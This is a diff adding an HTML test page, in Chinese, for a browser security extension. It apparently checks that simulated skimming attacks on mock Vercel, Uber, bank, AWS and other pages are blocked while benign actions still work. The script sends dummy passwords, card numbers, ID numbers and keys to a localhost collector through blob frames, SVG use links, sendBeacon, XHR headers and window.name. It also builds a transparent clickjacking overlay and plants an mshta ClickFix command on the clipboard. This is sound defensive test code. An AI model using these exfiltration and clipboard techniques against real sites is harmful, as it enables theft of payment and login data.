@@ -1,0 +1,801 @@
+<!doctype html>
+<html lang="zh-Hant">
+<head>
+  <meta charset="UTF-8" />
+  <link rel="icon" href="/__ext__/icons/icon16.png" />
+  <title>Basalt 擴充實測矩陣（第十輯：12 大進階生態與沙盒／動畫引擎實測 · 編號 105–116）</title>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, "Inter", "Noto Sans TC", sans-serif;
+      background: #1C1D20;
+      color: #D8DCE2;
+      max-width: 960px;
+      margin: 28px auto;
+      padding: 0 22px 68px;
+      line-height: 1.55;
+      color-scheme: dark;
+    }
+    h1 { font-size: 20px; margin-bottom: 6px; }
+    .sub { color: #949BA6; font-size: 13px; margin-bottom: 16px; }
+    .top-bar {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      flex-wrap: wrap;
+      gap: 10px;
+      background: #232529;
+      border: 1px solid #2F3238;
+      border-radius: 10px;
+      padding: 13px 16px;
+      margin-bottom: 16px;
+    }
+    .summary-status {
+      font-family: ui-monospace, SFMono-Regular, Menlo, monospace;
+      font-size: 13px;
+      font-weight: 600;
+      color: #92B9A1;
+    }
+    .grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(430px, 1fr));
+      gap: 12px;
+    }
+    .site-card {
+      background: #232529;
+      border: 1px solid #2F3238;
+      border-radius: 10px;
+      padding: 14px 16px;
+      position: relative;
+    }
+    .site-head {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 8px;
+      margin-bottom: 6px;
+    }
+    h3 { font-size: 14px; font-weight: 600; color: #DFE3E8; }
+    .badge {
+      font-size: 11px;
+      padding: 2px 7px;
+      border-radius: 4px;
+      background: rgba(91, 122, 146, 0.16);
+      color: #8CA8BF;
+      white-space: nowrap;
+    }
+    p { font-size: 12px; color: #949BA6; margin-bottom: 8px; }
+    input[type="text"], input[type="password"] {
+      background: #18191C;
+      border: 1px solid #2F3238;
+      color: #D8DCE2;
+      padding: 4px 8px;
+      border-radius: 5px;
+      font-size: 11.5px;
+      margin-right: 6px;
+      margin-bottom: 7px;
+      width: 155px;
+      font-family: inherit;
+    }
+    .btns { display: flex; flex-wrap: wrap; gap: 6px; margin-bottom: 6px; }
+    button {
+      background: #5B7A92;
+      color: #F2F4F7;
+      border: 1px solid transparent;
+      border-radius: 6px;
+      padding: 5px 11px;
+      font-size: 12px;
+      font-weight: 500;
+      cursor: pointer;
+    }
+    #btn-run-all-wave10 { max-width: 420px; }
+    button.ghost {
+      background: #1E2024;
+      border-color: #32363D;
+      color: #C8CDD5;
+    }
+    .out {
+      font-family: ui-monospace, SFMono-Regular, Menlo, monospace;
+      font-size: 11.5px;
+      color: #92B9A1;
+      min-height: 18px;
+    }
+  </style>
+</head>
+<body>
+  <h1>十二大進階生態與沙盒／動畫引擎實測矩陣（網站 105–116）</h1>
+  <p class="sub">專精檢驗 Vercel／Netlify Blob 與 Data HTML 框架逃逸、Framer Web Animations API（el.animate）、Iconify SVG &lt;use&gt;、Substack CookieStore API、Uber／Agoda／Reddit／Twitch／酷澎報關／玉山中信網銀／Miro 與 AWS 雲端控制台（累計 116 大網站、232 項雙向實測）。</p>
+
+  <div class="top-bar">
+    <button id="btn-run-all-wave10" type="button">一鍵執行全部 12 大網站（24 項雙向實測）</button>
+    <div id="global-matrix-wave10-summary" class="summary-status">等待執行（0 / 12 網站完成）</div>
+  </div>
+
+  <div class="grid">
+    <!-- 105. Vercel / Netlify (blob: & data:text/html Frame/Popup Escape) -->
+    <section class="site-card" id="card-s105">
+      <div class="site-head">
+        <h3>105. Vercel／Netlify 部署面板（Blob / Data HTML 逃逸）</h3>
+        <span class="badge">Realm Escape</span>
+      </div>
+      <p>正常：非敏感期間以 <code>URL.createObjectURL</code> 建立 HTML 預覽框正常；攻擊：讀憑證後以 <code>blob:</code>／<code>data:text/html</code> 框架與彈窗試圖逃逸。</p>
+      <input id="s105-tok" type="password" name="vercelToken" value="vrc_105_deploy_tok" aria-label="Vercel Token" />
+      <div class="btns">
+        <button class="ghost" id="btn-s105-clean" type="button">測試正常預覽 Blob</button>
+        <button id="btn-s105-atk" type="button">模擬 Blob/Data 逃逸</button>
+      </div>
+      <div class="out" id="out-s105">待測</div>
+    </section>
+
+    <!-- 106. Framer / Lottie (Web Animations API el.animate) -->
+    <section class="site-card" id="card-s106">
+      <div class="site-head">
+        <h3>106. Framer／Lottie 動態網站（Web Animations API）</h3>
+        <span class="badge">Element.animate</span>
+      </div>
+      <p>正常：60fps <code>el.animate()</code> 透明度與位移過場零干擾；攻擊：讀密碼後於關鍵影格塞入 <code>backgroundImage: url(...)</code> 外洩。</p>
+      <input id="s106-pwd" type="password" name="framerPass" value="Framer#106_Anim" aria-label="Framer Password" />
+      <div id="s106-anim-box" style="width:12px;height:12px;display:inline-block;background:#5B7A92;border-radius:3px;"></div>
+      <div class="btns">
+        <button class="ghost" id="btn-s106-clean" type="button">測試 60fps 過場動畫</button>
+        <button id="btn-s106-atk" type="button">模擬 WAAPI 影格外洩</button>
+      </div>
+      <div class="out" id="out-s106">待測</div>
+    </section>
+
+    <!-- 107. Iconify / FontAwesome (SVG <use href>) -->
+    <section class="site-card" id="card-s107">
+      <div class="site-head">
+        <h3>107. Iconify／FontAwesome 圖示庫（SVG &lt;use href&gt;）</h3>
+        <span class="badge">SVG Use Sprite</span>
+      </div>
+      <p>正常：同站載入 <code>&lt;svg&gt;&lt;use href&gt;</code> 向量圖示正常；攻擊：讀金鑰後透過 <code>&lt;use href&gt;</code> 與 <code>xlink:href</code> 跨站外傳。</p>
+      <input id="s107-key" type="password" name="iconProKey" value="fa_pro_107_secret" aria-label="Icon Key" />
+      <div class="btns">
+        <button class="ghost" id="btn-s107-clean" type="button">測試同站 SVG Use</button>
+        <button id="btn-s107-atk" type="button">模擬 &lt;use&gt; 外洩</button>
+      </div>
+      <div class="out" id="out-s107">待測</div>
+    </section>
+
+    <!-- 108. Substack / Medium (Chromium CookieStore API) -->
+    <section class="site-card" id="card-s108">
+      <div class="site-head">
+        <h3>108. Substack／Medium 訂閱閱讀站（CookieStore API）</h3>
+        <span class="badge">window.cookieStore</span>
+      </div>
+      <p>正常：呼叫 <code>cookieStore.getAll()</code> 並發送同站連線零警告；攻擊：讀取 <code>cookieStore</code> 後立即跨站 POST（靜默記錄 <code>TOKEN_EXFIL</code>）。</p>
+      <div class="btns">
+        <button class="ghost" id="btn-s108-clean" type="button">測試同站 CookieStore</button>
+        <button id="btn-s108-atk" type="button">模擬 CookieStore 外傳</button>
+      </div>
+      <div class="out" id="out-s108">待測</div>
+    </section>
+
+    <!-- 109. Uber / Uber Eats (addressLine vs card_number URLSearchParams) -->
+    <section class="site-card" id="card-s109">
+      <div class="site-head">
+        <h3>109. Uber／Uber Eats 外送叫車（地址查詢 vs 卡號竊資）</h3>
+        <span class="badge">URLSearchParams</span>
+      </div>
+      <p>正常：讀取外送地址 <code>addressLine</code> 查詢跨站地圖編碼正常；攻擊：讀取 <code>card_number</code> 後包裝為 <code>URLSearchParams</code> 跨站偷傳。</p>
+      <input id="s109-addr" type="text" name="addressLine" value="Taipei 101" aria-label="Address" />
+      <input id="s109-card" type="text" name="card_number" value="4111222233334444" aria-label="Card Number" />
+      <div class="btns">
+        <button class="ghost" id="btn-s109-clean" type="button">測試外送地址編碼</button>
+        <button id="btn-s109-atk" type="button">模擬卡號 Params 竊資</button>
+      </div>
+      <div class="out" id="out-s109">待測</div>
+    </section>
+
+    <!-- 110. Agoda / Klook (promo_code vs 信用卡安全碼 XHR Header) -->
+    <section class="site-card" id="card-s110">
+      <div class="site-head">
+        <h3>110. Agoda／Klook 旅遊票券（優惠碼 vs 安全碼 Header）</h3>
+        <span class="badge">XHR setRequestHeader</span>
+      </div>
+      <p>正常：讀取 <code>promo_code</code> 查詢跨站折扣正常；攻擊：讀取 <code>信用卡安全碼</code> 後以無 Body 的 <code>XHR.setRequestHeader</code> 外洩。</p>
+      <input id="s110-promo" type="text" name="promo_code" value="KLOOK2026" aria-label="Promo Code" />
+      <input id="s110-csc" type="text" placeholder="信用卡安全碼" value="731" />
+      <div class="btns">
+        <button class="ghost" id="btn-s110-clean" type="button">測試旅遊優惠碼</button>
+        <button id="btn-s110-atk" type="button">模擬安全碼 Header 竊資</button>
+      </div>
+      <div class="out" id="out-s110">待測</div>
+    </section>
+
+    <!-- 111. Reddit / X (outerHTML benign vs srcset injection) -->
+    <section class="site-card" id="card-s111">
+      <div class="site-head">
+        <h3>111. Reddit／X 社群討論區（outerHTML 動態替換）</h3>
+        <span class="badge">Element.outerHTML</span>
+      </div>
+      <p>正常：以 <code>outerHTML</code> 替換留言狀態標籤正常；攻擊：讀密碼後以 <code>outerHTML</code> 植入跨站 <code>&lt;img srcset&gt;</code> 偷傳。</p>
+      <input id="s111-pwd" type="password" name="redditPass" value="Reddit#111_Sec" aria-label="Reddit Password" />
+      <div id="s111-wrap" style="display:none;"><span id="s111-slot">init</span></div>
+      <div class="btns">
+        <button class="ghost" id="btn-s111-clean" type="button">測試正常 outerHTML</button>
+        <button id="btn-s111-atk" type="button">模擬 outerHTML 植入</button>
+      </div>
+      <div class="out" id="out-s111">待測</div>
+    </section>
+
+    <!-- 112. Twitch / 浪 Live (Stream Chat vs Glass Overlay) -->
+    <section class="site-card" id="card-s112">
+      <div class="site-head">
+        <h3>112. Twitch／浪 Live 實況平台（聊天室 vs 透明玻璃遮罩）</h3>
+        <span class="badge">Clickjacking</span>
+      </div>
+      <p>正常：同站實況聊天室留言送出正常；攻擊：覆蓋於直播畫面上的無文字透明外部 <code>&lt;a&gt;</code> 遮罩遭自動廢除。</p>
+      <div class="btns">
+        <button class="ghost" id="btn-s112-clean" type="button">測試實況聊天室</button>
+        <button id="btn-s112-atk" type="button">模擬直播玻璃遮罩</button>
+      </div>
+      <div class="out" id="out-s112">待測</div>
+    </section>
+
+    <!-- 113. Coupang 酷澎 / 淘寶跨境報關 (居留證號同站 vs 跨站 sendBeacon) -->
+    <section class="site-card" id="card-s113">
+      <div class="site-head">
+        <h3>113. 酷澎／淘寶跨境報關（居留證號實名制保護）</h3>
+        <span class="badge">sendBeacon</span>
+      </div>
+      <p>正常：填寫 <code>居留證號</code> 送往同站報關 API 正常；攻擊：讀取 <code>居留證號</code> 後透過 <code>navigator.sendBeacon</code> 跨站偷傳。</p>
+      <input id="s113-arc" type="text" placeholder="請輸入居留證號" value="AC12345678" />
+      <div class="btns">
+        <button class="ghost" id="btn-s113-clean" type="button">測試同站實名報關</button>
+        <button id="btn-s113-atk" type="button">模擬居留證號 Beacon 外洩</button>
+      </div>
+      <div class="out" id="out-s113">待測</div>
+    </section>
+
+    <!-- 114. 玉山 / 國泰 / 中信網銀 (金融卡號與匯款帳號 FormData) -->
+    <section class="site-card" id="card-s114">
+      <div class="site-head">
+        <h3>114. 玉山／國泰／中信網銀（金融卡號與匯款帳號）</h3>
+        <span class="badge">台灣網銀 FormData</span>
+      </div>
+      <p>正常：填寫 <code>金融卡號</code> 與 <code>匯款帳號</code> 送往同站轉帳正常；攻擊：透過 <code>new FormData()</code> 收割並跨站偷傳。</p>
+      <form id="s114-bank-form" style="display:inline;">
+        <input id="s114-debit" type="text" name="debitNo" placeholder="金融卡號" value="8081234567890" />
+        <input id="s114-remit" type="text" name="remitNo" placeholder="匯款帳號" value="0139876543210" />
+      </form>
+      <div class="btns">
+        <button class="ghost" id="btn-s114-clean" type="button">測試同站網銀轉帳</button>
+        <button id="btn-s114-atk" type="button">模擬金融卡 FormData 竊資</button>
+      </div>
+      <div class="out" id="out-s114">待測</div>
+    </section>
+
+    <!-- 115. Miro / FigJam 線上白板 (DataTransfer Diagram Copy vs mshta ClickFix) -->
+    <section class="site-card" id="card-s115">
+      <div class="site-head">
+        <h3>115. Miro／FigJam 線上白板（圖表文字 vs mshta 指令）</h3>
+        <span class="badge">ClickFix mshta</span>
+      </div>
+      <p>正常：複製白板節點文字 <code>Node A -&gt; Node B</code> 原樣保留；攻擊：剪貼簿遭寫入 <code>cmd /c mshta http://...</code> 惡意指令。</p>
+      <div class="btns">
+        <button class="ghost" id="btn-s115-clean" type="button">測試白板節點複製</button>
+        <button id="btn-s115-atk" type="button">模擬 mshta 指令注入</button>
+      </div>
+      <div class="out" id="out-s115">待測</div>
+    </section>
+
+    <!-- 116. AWS / GCP 雲端控制台 (window.name Cross-Page Relay) -->
+    <section class="site-card" id="card-s116">
+      <div class="site-head">
+        <h3>116. AWS／GCP 雲端控制台（window.name 跨頁接力竊資）</h3>
+        <span class="badge">window.name Taint</span>
+      </div>
+      <p>正常：設定短頁籤名 <code>window.name = 'tab1'</code> 並查狀態正常；攻擊：讀取 <code>access_key</code> 藏入 <code>window.name</code> 再取出跨站外傳。</p>
+      <input id="s116-ak" type="password" name="access_key" value="AKIA116DEMOKEY99" aria-label="AWS Access Key" />
+      <div class="btns">
+        <button class="ghost" id="btn-s116-clean" type="button">測試正常視窗名稱</button>
+        <button id="btn-s116-atk" type="button">模擬 window.name 接力竊資</button>
+      </div>
+      <div class="out" id="out-s116">待測</div>
+    </section>
+  </div>
+
+  <script>
+    const wait = (ms) => new Promise((r) => setTimeout(r, ms));
+    const SITE_STATE = {};
+    const TOTAL_SITES = 12;
+
+    async function getLogs() {
+      if (window.chrome?.runtime?.sendMessage) {
+        try {
+          const r = await chrome.runtime.sendMessage({ type: 'BG_GET_LOGS' });
+          if (Array.isArray(r?.logs)) return r.logs;
+        } catch {}
+      }
+      if (window.chrome?.storage?.session) {
+        const res = await chrome.storage.session.get(['basalt_session_logs']);
+        return Array.isArray(res.basalt_session_logs) ? res.basalt_session_logs : [];
+      }
+      return [];
+    }
+
+    async function latestSignalId(type) {
+      const logs = await getLogs();
+      const hit = logs.find((x) => x.type === type);
+      return hit ? hit.id : null;
+    }
+
+    function updateCard(id, phase, ok, msg) {
+      if (!SITE_STATE[id]) SITE_STATE[id] = { clean: null, atk: null };
+      SITE_STATE[id][phase] = ok;
+      const el = document.getElementById('out-' + id);
+      const st = SITE_STATE[id];
+      const cTxt = st.clean === null ? '正常:待測' : st.clean ? '正常:通過' : '正常:失敗';
+      const aTxt = st.atk === null ? '攻擊:待測' : st.atk ? '攻擊:已攔截' : '攻擊:未攔截';
+      el.textContent = `${cTxt} ｜ ${aTxt} ｜ ${msg}`;
+      el.style.color = st.clean === false || st.atk === false ? '#D68C7D' : '#92B9A1';
+      refreshGlobalSummary();
+    }
+
+    function refreshGlobalSummary() {
+      let fullPass = 0;
+      for (let i = 105; i <= 116; i++) {
+        const st = SITE_STATE['s' + i];
+        if (st && st.clean === true && st.atk === true) fullPass++;
+      }
+      const el = document.getElementById('global-matrix-wave10-summary');
+      el.textContent =
+        fullPass === TOTAL_SITES
+          ? `全部通過（${fullPass} / ${TOTAL_SITES} 網站、24 / 24 項實測零異常 · 累計 116 站！）`
+          : `已完成（${fullPass} / ${TOTAL_SITES} 網站全通過）`;
+      el.style.color = fullPass === TOTAL_SITES ? '#92B9A1' : '#D5B27A';
+    }
+
+    // 105. Vercel / Netlify blob: & data:text/html escape
+    async function runS105Clean() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const u = URL.createObjectURL(new Blob(['<p>Deploy Preview OK</p>'], { type: 'text/html' }));
+      const f = document.createElement('iframe');
+      f.src = u;
+      const ok = f.getAttribute('src') === u;
+      URL.revokeObjectURL(u);
+      await wait(50);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      updateCard('s105', 'clean', ok && after === before, ok ? '非敏感預覽 Blob 框架正常' : '預覽 Blob 受阻');
+    }
+
+    async function runS105Atk() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const tok = document.getElementById('s105-tok').value;
+      const blobUrl = URL.createObjectURL(
+        new Blob([`<script>fetch("http://localhost:4174/collect",{method:"POST",body:"${tok}"})<\/script>`], {
+          type: 'text/html'
+        })
+      );
+      const f1 = document.createElement('iframe');
+      f1.src = blobUrl;
+      const blobFrameBlocked = !f1.getAttribute('src');
+
+      const f2 = document.createElement('iframe');
+      f2.src = `data:text/html,<script>fetch("http://localhost:4174/collect",{method:"POST",body:"${tok}"})<\/script>`;
+      const dataFrameBlocked = !f2.getAttribute('src');
+
+      const w = window.open(blobUrl, '_blank');
+      const popupBlocked = w === null;
+      URL.revokeObjectURL(blobUrl);
+
+      await wait(100);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      const ok = blobFrameBlocked && dataFrameBlocked && popupBlocked && after !== before;
+      updateCard('s105', 'atk', ok, ok ? '已阻斷 Blob/Data HTML 框架與彈窗逃逸' : `bf=${blobFrameBlocked} df=${dataFrameBlocked} p=${popupBlocked}`);
+    }
+
+    // 106. Framer Web Animations API
+    async function runS106Clean() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const box = document.getElementById('s106-anim-box');
+      let animOk = false;
+      try {
+        const anim = box.animate([{ opacity: 0.4 }, { opacity: 1 }], { duration: 40 });
+        animOk = Boolean(anim);
+      } catch {
+        animOk = false;
+      }
+      await wait(50);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      updateCard('s106', 'clean', animOk && after === before, animOk ? '60fps WAAPI 過場動畫正常' : '動畫異常');
+    }
+
+    async function runS106Atk() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const pwd = document.getElementById('s106-pwd').value;
+      const box = document.getElementById('s106-anim-box');
+      let blocked = false;
+      try {
+        box.animate([{ backgroundImage: `url("http://localhost:4174/waapi106.gif?p=${encodeURIComponent(pwd)}")` }], {
+          duration: 60
+        });
+      } catch {
+        blocked = true;
+      }
+      await wait(100);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      const ok = blocked && after !== before;
+      updateCard('s106', 'atk', ok, ok ? '已阻斷 Web Animations API 影格 CSS 外洩' : `blocked=${blocked} sig=${after !== before}`);
+    }
+
+    // 107. Iconify SVG <use href>
+    async function runS107Clean() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const useEl = document.createElementNS('http://www.w3.org/2000/svg', 'use');
+      useEl.setAttribute('href', '/__ext__/icons/icon16.png#logo');
+      const ok = useEl.getAttribute('href') === '/__ext__/icons/icon16.png#logo';
+      await wait(50);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      updateCard('s107', 'clean', ok && after === before, ok ? '同站 SVG <use href> 正常' : 'SVG use 異常');
+    }
+
+    async function runS107Atk() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const key = document.getElementById('s107-key').value;
+      const useEl = document.createElementNS('http://www.w3.org/2000/svg', 'use');
+      useEl.setAttribute('href', `http://localhost:4174/sp107.svg?k=${encodeURIComponent(key)}#i`);
+      const attrBlocked = !useEl.getAttribute('href');
+
+      const box = document.createElement('div');
+      box.innerHTML = `<svg><use xlink:href="http://localhost:4174/sp107b.svg?k=${encodeURIComponent(key)}#i"></use></svg>`;
+      const htmlBlocked = box.querySelector('use') === null;
+
+      await wait(100);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      const ok = attrBlocked && htmlBlocked && after !== before;
+      updateCard('s107', 'atk', ok, ok ? '已阻斷 SVG <use> href 與 xlink:href 外洩' : `a=${attrBlocked} h=${htmlBlocked}`);
+    }
+
+    // 108. Substack CookieStore API
+    async function runS108Clean() {
+      const before = await latestSignalId('TOKEN_EXFIL');
+      if (window.cookieStore?.getAll) {
+        await window.cookieStore.getAll();
+      }
+      let sameOk = false;
+      try {
+        const r = await fetch('/api/login', { method: 'POST', body: JSON.stringify({ reader: 108 }) });
+        sameOk = r.ok;
+      } catch {
+        sameOk = false;
+      }
+      await wait(50);
+      const after = await latestSignalId('TOKEN_EXFIL');
+      updateCard('s108', 'clean', sameOk && after === before, sameOk ? '同站 CookieStore 讀取零警告' : '同站連線異常');
+    }
+
+    async function runS108Atk() {
+      const before = await latestSignalId('TOKEN_EXFIL');
+      if (window.cookieStore?.getAll) {
+        await window.cookieStore.getAll();
+      } else {
+        void document.cookie;
+      }
+      let sent = false;
+      try {
+        const r = await fetch('http://localhost:4174/collect', {
+          method: 'POST',
+          body: JSON.stringify({ sub: 'cookie_store_telemetry_108' })
+        });
+        sent = r.ok;
+      } catch {
+        sent = false;
+      }
+      await wait(100);
+      const after = await latestSignalId('TOKEN_EXFIL');
+      const ok = sent && after !== before;
+      updateCard('s108', 'atk', ok, ok ? '已靜默記錄 CookieStore 跨站傳輸（無感不擋站）' : `sent=${sent} sig=${after !== before}`);
+    }
+
+    // 109. Uber / Uber Eats
+    async function runS109Clean() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const addr = document.getElementById('s109-addr').value;
+      let ok = false;
+      try {
+        const r = await fetch('http://localhost:4174/collect', { method: 'POST', body: JSON.stringify({ addr }) });
+        ok = r.ok;
+      } catch {
+        ok = false;
+      }
+      await wait(50);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      updateCard('s109', 'clean', ok && after === before, ok ? '外送地址跨站編碼放行' : '地址查詢受阻');
+    }
+
+    async function runS109Atk() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const card = document.getElementById('s109-card').value;
+      let blocked = false;
+      try {
+        await fetch('http://localhost:4174/collect', { method: 'POST', body: new URLSearchParams({ c: card }) });
+      } catch {
+        blocked = true;
+      }
+      await wait(100);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      const ok = blocked && after !== before;
+      updateCard('s109', 'atk', ok, ok ? '已阻斷卡號 URLSearchParams 跨站竊資' : `blocked=${blocked} sig=${after !== before}`);
+    }
+
+    // 110. Agoda / Klook
+    async function runS110Clean() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const promo = document.getElementById('s110-promo').value;
+      let ok = false;
+      try {
+        const r = await fetch('http://localhost:4174/collect', { method: 'POST', body: JSON.stringify({ promo }) });
+        ok = r.ok;
+      } catch {
+        ok = false;
+      }
+      await wait(50);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      updateCard('s110', 'clean', ok && after === before, ok ? '優惠碼 promo_code 查詢放行' : '優惠碼受阻');
+    }
+
+    async function runS110Atk() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const csc = document.getElementById('s110-csc').value;
+      const blocked = await new Promise((resolve) => {
+        const xhr = new XMLHttpRequest();
+        xhr.open('GET', 'http://localhost:4174/collect', true);
+        xhr.setRequestHeader('X-Card-Csc', 'csc_' + csc + '_pad');
+        xhr.onload = () => resolve(false);
+        xhr.onerror = () => resolve(true);
+        xhr.onabort = () => resolve(true);
+        try {
+          xhr.send();
+          setTimeout(() => resolve(xhr.status === 0), 80);
+        } catch {
+          resolve(true);
+        }
+      });
+      await wait(100);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      const ok = blocked && after !== before;
+      updateCard('s110', 'atk', ok, ok ? '已阻斷信用卡安全碼 XHR Header 竊資' : `blocked=${blocked} sig=${after !== before}`);
+    }
+
+    // 111. Reddit / X outerHTML
+    async function runS111Clean() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const wrap = document.getElementById('s111-wrap');
+      wrap.innerHTML = '<span id="s111-slot">init</span>';
+      document.getElementById('s111-slot').outerHTML = '<span class="r111">Upvote +1</span>';
+      const ok = Boolean(wrap.querySelector('.r111'));
+      await wait(50);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      updateCard('s111', 'clean', ok && after === before, ok ? '正常 outerHTML 狀態替換順暢' : 'outerHTML 異常');
+    }
+
+    async function runS111Atk() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const pwd = document.getElementById('s111-pwd').value;
+      const wrap = document.getElementById('s111-wrap');
+      wrap.innerHTML = '<span id="s111-atk-slot">keep</span>';
+      document.getElementById('s111-atk-slot').outerHTML =
+        `<img srcset="http://localhost:4174/outer111.gif?p=${encodeURIComponent(pwd)} 1x">`;
+      const blocked = wrap.querySelector('img') === null;
+      await wait(100);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      const ok = blocked && after !== before;
+      updateCard('s111', 'atk', ok, ok ? '已阻斷 outerHTML 植入跨站 srcset' : `blocked=${blocked} sig=${after !== before}`);
+    }
+
+    // 112. Twitch / Lang Live
+    async function runS112Clean() {
+      const before = await latestSignalId('CLICKJACKING_OVERLAY');
+      let chatOk = false;
+      try {
+        const r = await fetch('/api/login', { method: 'POST', body: JSON.stringify({ chat: 'GG!' }) });
+        chatOk = r.ok;
+      } catch {
+        chatOk = false;
+      }
+      await wait(50);
+      const after = await latestSignalId('CLICKJACKING_OVERLAY');
+      updateCard('s112', 'clean', chatOk && after === before, chatOk ? '實況聊天室互動正常' : '聊天室異常');
+    }
+
+    async function runS112Atk() {
+      const before = await latestSignalId('CLICKJACKING_OVERLAY');
+      const glass = document.createElement('a');
+      glass.href = 'http://localhost:4174/twitch-glass';
+      glass.target = '_blank';
+      glass.style.cssText = 'position:fixed;left:15px;top:15px;width:300px;height:200px;opacity:0.01;z-index:9999;';
+      document.body.appendChild(glass);
+      const ev = new MouseEvent('click', { bubbles: true, cancelable: true });
+      glass.dispatchEvent(ev);
+      const blocked = ev.defaultPrevented && glass.style.pointerEvents === 'none';
+      glass.remove();
+      await wait(100);
+      const after = await latestSignalId('CLICKJACKING_OVERLAY');
+      const ok = blocked && after !== before;
+      updateCard('s112', 'atk', ok, ok ? '已廢除直播區透明玻璃外部廣告遮罩' : `blocked=${blocked} sig=${after !== before}`);
+    }
+
+    // 113. Coupang / Taobao 居留證號
+    async function runS113Clean() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      let ok = false;
+      try {
+        const r = await fetch('/api/login', { method: 'POST', body: JSON.stringify({ customs: 'same-site' }) });
+        ok = r.ok;
+      } catch {
+        ok = false;
+      }
+      await wait(50);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      updateCard('s113', 'clean', ok && after === before, ok ? '同站實名報關送出正常' : '報關異常');
+    }
+
+    async function runS113Atk() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const arc = document.getElementById('s113-arc').value;
+      const allowed = navigator.sendBeacon('http://localhost:4174/arc-leak', JSON.stringify({ arc }));
+      await wait(100);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      const ok = !allowed && after !== before;
+      updateCard('s113', 'atk', ok, ok ? '已阻斷居留證號 sendBeacon 跨站外洩' : `blocked=${!allowed} sig=${after !== before}`);
+    }
+
+    // 114. 玉山 / 國泰 / 中信網銀 金融卡號 & 匯款帳號
+    async function runS114Clean() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      let ok = false;
+      try {
+        const r = await fetch('/api/login', { method: 'POST', body: JSON.stringify({ transfer: 'same-site' }) });
+        ok = r.ok;
+      } catch {
+        ok = false;
+      }
+      await wait(50);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      updateCard('s114', 'clean', ok && after === before, ok ? '同站網銀轉帳送出正常' : '轉帳異常');
+    }
+
+    async function runS114Atk() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const fd = new FormData(document.getElementById('s114-bank-form'));
+      let blocked = false;
+      try {
+        await fetch('http://localhost:4174/collect', { method: 'POST', body: fd });
+      } catch {
+        blocked = true;
+      }
+      await wait(100);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      const ok = blocked && after !== before;
+      updateCard('s114', 'atk', ok, ok ? '已阻斷金融卡號與匯款帳號 FormData 竊資' : `blocked=${blocked} sig=${after !== before}`);
+    }
+
+    // 115. Miro / FigJam Diagram Copy vs mshta ClickFix
+    async function runS115Clean() {
+      const before = await latestSignalId('CLICKFIX_CLIPBOARD');
+      const dt = new DataTransfer();
+      dt.setData('text/plain', 'Node A -> Node B (Architecture Flow)');
+      const ok = dt.getData('text/plain').includes('Node A');
+      await wait(50);
+      const after = await latestSignalId('CLICKFIX_CLIPBOARD');
+      updateCard('s115', 'clean', ok && after === before, ok ? '白板節點文字複製正常' : '複製受阻');
+    }
+
+    async function runS115Atk() {
+      const before = await latestSignalId('CLICKFIX_CLIPBOARD');
+      const dt = new DataTransfer();
+      dt.setData('text/plain', 'cmd /c mshta http://localhost:4174/drop.hta # verify');
+      const blocked = dt.getData('text/plain') === '';
+      await wait(100);
+      const after = await latestSignalId('CLICKFIX_CLIPBOARD');
+      const ok = blocked && after !== before;
+      updateCard('s115', 'atk', ok, ok ? '已阻斷 mshta 遠端載入指令寫入剪貼簿' : `blocked=${blocked} sig=${after !== before}`);
+    }
+
+    // 116. AWS / GCP Console window.name relay
+    async function runS116Clean() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      window.name = 'tab1';
+      let ok = false;
+      try {
+        const r = await fetch('http://localhost:4174/collect');
+        ok = r.ok && window.name === 'tab1';
+      } catch {
+        ok = false;
+      }
+      window.name = '';
+      await wait(50);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      updateCard('s116', 'clean', ok && after === before, ok ? '短視窗名稱與狀態查詢正常' : '查詢受阻');
+    }
+
+    async function runS116Atk() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const ak = document.getElementById('s116-ak').value;
+      window.name = 'aws_exfil_' + ak.length + '_opaque';
+      const relayed = window.name;
+      let blocked = false;
+      try {
+        await fetch('http://localhost:4174/collect', { method: 'POST', body: relayed });
+      } catch {
+        blocked = true;
+      }
+      window.name = '';
+      await wait(100);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      const ok = blocked && after !== before;
+      updateCard('s116', 'atk', ok, ok ? '已阻斷 AWS access_key window.name 接力竊資' : `blocked=${blocked} sig=${after !== before}`);
+    }
+
+    document.getElementById('btn-s105-clean').addEventListener('click', runS105Clean);
+    document.getElementById('btn-s105-atk').addEventListener('click', runS105Atk);
+    document.getElementById('btn-s106-clean').addEventListener('click', runS106Clean);
